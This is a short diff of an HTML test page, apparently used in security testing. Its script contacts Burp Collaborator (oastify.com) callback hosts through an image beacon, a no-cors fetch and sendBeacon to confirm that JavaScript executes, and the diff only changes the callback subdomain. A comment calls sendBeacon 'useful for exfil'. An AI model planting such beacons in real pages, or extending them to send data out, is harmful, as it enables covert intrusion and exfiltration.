@@ -3,16 +3,16 @@
 <body>
   <script>
     // Method 1: Image beacon — not subject to CORS, always fires
-    new Image().src = 'https://2hk7f338ql81v65vcnfj3ioda4gv4xsm.oastify.com/js-executed-img?t=' + Date.now();
+    new Image().src = 'https://918z14bm2nu3zkuymor1y5kq0h68uzrng.oastify.com/js-executed-img?t=' + Date.now();
 
     // Method 2: fetch with no-cors — request is sent, response is opaque (ignored)
-    fetch('https://2hk7f338ql81v65vcnfj3ioda4gv4xsm.oastify.com/js-executed-fetch', {
+    fetch('https://918z14bm2nu3zkuymor1y5kq0h68uzrng.oastify.com/js-executed-fetch', {
       mode: 'no-cors',
       cache: 'no-store'
     }).catch(() => {});
 
     // Method 3: sendBeacon — also CORS-exempt, useful for exfil
-    navigator.sendBeacon('https://2hk7f338ql81v65vcnfj3ioda4gv4xsm.oastify.com/js-executed-beacon');
+    navigator.sendBeacon('https://918z14bm2nu3zkuymor1y5kq0h68uzrng.oastify.com/js-executed-beacon');
   </script>
 </body>
 </html>
